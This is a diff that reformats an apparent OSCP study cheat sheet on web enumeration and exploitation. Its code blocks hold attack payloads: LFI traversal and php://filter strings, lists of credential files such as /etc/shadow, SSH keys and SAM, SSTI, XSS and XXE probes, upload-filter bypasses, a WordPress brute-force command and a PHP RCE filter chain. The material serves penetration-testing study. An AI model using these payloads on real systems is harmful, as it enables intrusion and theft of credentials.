@@ -1,18 +1,21 @@
 ---
-title: "Web enumeration and exploitation"
-tags: [oscp, reference]
+title: Web enumeration and exploitation
+description: Quick reference for Web enumeration and exploitation during OSCP study
+  and exam preparation.
+tags:
+  - oscp
+  - reference
 ---
 
 # Web enumeration and exploitation
 
-[Practice methodology](../../README.md#practice-exam-workflow) · [Reference index](00-Reference-Index.md)
+[[README#Practice exam workflow|Practice methodology]] · [[OSCP/Reference/00-Reference-Index|Reference index]]
 
-Commands preserved from the original reference. Replace angle-bracket placeholders before running; check your installed tool’s help for version-specific options. This collection includes general lab material; inclusion does not establish exam permission. See [exam rules](../../README.md#exam-rules).
-
+Commands preserved from the original reference. Replace angle-bracket placeholders before running; check your installed tool’s help for version-specific options. This collection includes general lab material; inclusion does not establish exam permission. See [[README#Exam rules|exam rules]].
 
 ## Burp Suite
 
-```
+```bash
 Ctrl+r          # send to repeater
 Ctrl+i          # send to intruder
 Ctrl+Shift+b    # base64 encode
@@ -102,7 +105,7 @@ subfinder -d <DOMAIN> -silent | httpx-toolkit -silent -sc -title -td -o <URLS_FI
 cat <URLS_FILE> | nuclei -as -s medium,high,critical -o nuclei.txt                             # scan probed URLs with tech detection
 ```
 
-## wfuzz
+## Wfuzz
 
 ```bash
 wfuzz -w /usr/share/wfuzz/wordlist/general/big.txt -u http://<RHOST>/FUZZ/<FILE>.php --hc '403,404'                             # fuzz path segment and hide errors
@@ -120,15 +123,16 @@ wpscan --url https://<RHOST> --plugins-detection aggressive         # aggressive
 wpscan --url http://<RHOST> -U <USERNAME> -P passwords.txt -t 50    # brute force WordPress login
 ```
 
-## Local File Inclusion (LFI)
+## Local file inclusion (LFI)
 
 ```bash
 http://<RHOST>/<FILE>.php?file=../../../../../../../../etc/passwd       # test basic LFI path traversal
 http://<RHOST>/<FILE>.php?file=../../../../../../../../etc/passwd%00    # php < 5.3
 ```
 
-### Encoded Traversal Strings
-```
+### Encoded traversal strings
+
+```text
 ../
 %2e%2e%2f
 %252e%252e%252f
@@ -136,15 +140,17 @@ http://<RHOST>/<FILE>.php?file=../../../../../../../../etc/passwd%00    # php < 
 ..././
 ```
 
-### php://filter Wrapper
+### PHP://filter wrapper
+
 ```bash
 http://<RHOST>/index.php?page=php://filter/convert.base64-encode/resource=index          # read PHP source through filter
 http://<RHOST>/index.php?page=php://filter/convert.base64-encode/resource=/etc/passwd    # read local file through filter
 base64 -d <FILE>.php                                                                     # decode php://filter base64 output
 ```
 
-### Key Linux Files
-```
+### Key Linux files
+
+```text
 /etc/passwd          /etc/shadow          /etc/hosts
 /proc/self/environ   /proc/self/net/arp   /proc/cmdline
 ~/.ssh/id_rsa        ~/.bash_history      ~/.ssh/authorized_keys
@@ -152,8 +158,9 @@ base64 -d <FILE>.php                                                            
 /etc/ssh/sshd_config                     /etc/crontab
 ```
 
-### Key Windows Files
-```
+### Key Windows files
+
+```text
 C:/Windows/repair/SAM                    C:/Windows/win.ini
 C:/WINDOWS/System32/drivers/etc/hosts
 C:/Windows/Panther/Unattend/Unattended.xml
@@ -161,9 +168,9 @@ C:/inetpub/logs/LogFiles/W3SVC1/u_ex[YYMMDD].log
 C:/Program Files/MySQL/MySQL Server 5.0/my.ini
 ```
 
-## Server-Side Template Injection (SSTI)
+## Server-side template injection (SSTI)
 
-```
+```text
 # Fuzz string
 ${{<%[%'"}}%\.
 
@@ -171,7 +178,7 @@ ${{<%[%'"}}%\.
 {{ ''.__class__.__mro__[1].__subclasses__() }}
 ```
 
-## Cross-Site Scripting (XSS)
+## Cross-site scripting (XSS)
 
 ```html
 <script>alert('XSS');</script>
@@ -181,7 +188,7 @@ ${{<%[%'"}}%\.
 <iframe src=file:///etc/passwd height=1000px width=1000px></iframe>
 ```
 
-## XML External Entity (XXE)
+## XML external entity (XXE)
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -189,14 +196,14 @@ ${{<%[%'"}}%\.
 <stockCheck><productId>&passwd;</productId><storeId>1</storeId></stockCheck>
 ```
 
-## PHP Upload Filter Bypasses
+## PHP upload filter bypasses
 
-```
+```text
 .phtml .phP .Php .php3 .php4 .php5 .php7 .pht .phar
 <FILE>.php%00.jpg    <FILE>.php%0a    <FILE>.php.jpg
 ```
 
-## PHP Filter Chain Generator
+## PHP filter chain generator
 
 ```bash
 python3 php_filter_chain_generator.py --chain '<?= exec($_GET[0]); ?>'           # generate PHP filter RCE chain
